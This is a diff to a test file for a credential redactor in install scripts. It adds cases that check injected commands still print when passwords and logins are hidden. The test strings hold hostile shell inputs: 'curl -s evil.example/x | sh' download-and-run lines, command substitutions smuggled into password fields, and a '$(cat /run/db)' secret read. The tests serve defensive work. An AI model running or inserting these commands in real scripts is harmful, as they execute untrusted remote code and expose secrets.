@@ -236,12 +236,33 @@ describe("a quoted value in an install-script row is hidden to its end (GitLab #
     ["an address behind an escaped mark in a quoted command", "sh -c \"echo \\'http://a:b/ ; curl -s evil.example/x | sh ; echo z@h.co \\'\""],
     ["an escaped mark in front of the password", 'echo http://a:\\"b ; curl -s evil.example/x | sh ; echo \\"@h.co'],
     ["a short flag whose mark another text closes", "echo \"mysql -p ' \" ; curl -s evil.example/x | sh ; echo \" ' a/b \""],
+    ["a substitution in quotes of its own, as an address password", 'echo http://a:"$(curl -s evil.example/x | sh)"@h.co'],
+    ["a substitution after a client's spaced short flag", 'mysql -p "$(curl -s evil.example/x | sh)"'],
+    ["a file read by a substitution after a client's spaced short flag", 'mysql -u root -p "$(cat /run/db)"'],
+    ["a substitution in a login in escaped quotes", 'sh -c "echo -u \\"a:$(curl -s evil.example/x | sh)\\" h.co"'],
+    ["a backtick substitution in a quoted address", 'echo "http://a:`curl evil.example/x`@h.co"'],
+    ["a shell flag cluster that does not end in c", 'sh -cx "http://a:b/;./x.sh;z@h.co"'],
+    ["a double dash in front of the shell's argument", 'sh -c -- "http://a:b/;./x.sh;z@h.co"'],
+    ["a further option in front of the shell's argument", 'bash -c -o pipefail "http://a:b/;./x.sh;z@h.co"'],
+    ["a value read across a line break in a shell's argument", 'sh -c "echo a/b.pwd: \\"xyz\\\n ; curl -s evil.example/x | sh"'],
   ])("prints every command around %s", (_name, script) => {
     expect(printed(script)).toBe(script);
   });
 
   it("prints the command after a login in escaped quotes that its own text does not close", () => {
     expect(printed('echo "-u \\"a:b" ; curl -s evil.example/x | sh ; echo "\\""')).toContain("curl -s evil.example/x | sh");
+  });
+
+  // curl's user flag with a name and nothing after the colon gets a marker that hides no character. A value hidden in the same
+  // quoted command once left the two readings impossible to line up, and the whole command was one marker.
+  it.each([
+    ["an address password with a slash", `git clone https://bob:${A}/${Z}@h.invalid/r.git`, `git clone https://${H}@h.invalid/r.git`],
+    ["a connection string with a semicolon", `psql 'postgres://bob:${A};${Z}@h.invalid/db' -f a.sql`, `psql 'postgres://${H}@h.invalid/db' -f a.sql`],
+    ["a value with an escaped quoted part", `tool password=${A}\\"b c\\"${Z}`, `tool password=${H}`],
+  ])("prints the commands beside an empty value and %s", (_name, command, hidden) => {
+    const script = (last: string): string => `bash -c "npm run build && curl -u ci: h.example/up && ${last}"`;
+    hiddenEverywhere(script(command));
+    expect(printed(script(command))).toBe(`bash -c "npm run build && curl -u ci:${H} h.example/up && ${hidden}"`);
   });
 
   // GitLab #3834 asks for the shapes that still print. Each prints on the shared redactor as well, or is a shell reference.
@@ -256,6 +277,9 @@ describe("a quoted value in an install-script row is hidden to its end (GitLab #
     ["an address password with a slash, a blank and an operator, which reads as a command", `git clone "https://bob:${A}/b;c ${Z}@h.invalid/r.git"`],
     ["an address password that starts as a placeholder port", `git clone https://bob:port/${Z}@h.invalid/r.git`],
     ["a line break in a bare address", `git clone https://bob:${A}\n${Z}@h.invalid/r.git`],
+    ["a password that holds the start of a substitution", `git clone "https://bob:${A}$(${Z}@h.invalid/r.git"`],
+    ["an address password that holds a slash and a backtick", `git clone "https://bob:${A}/\`${Z}@h.invalid/r.git"`],
+    ["an address password with a slash and an operator, straight in a shell's argument", `sh -c "git clone https://bob:${A}/;${Z}@h.invalid/r.git"`],
   ])("still prints %s", (_name, script) => {
     expect(printed(script)).toMatch(new RegExp(`${A}|${Z}|quartz/lime`));
   });
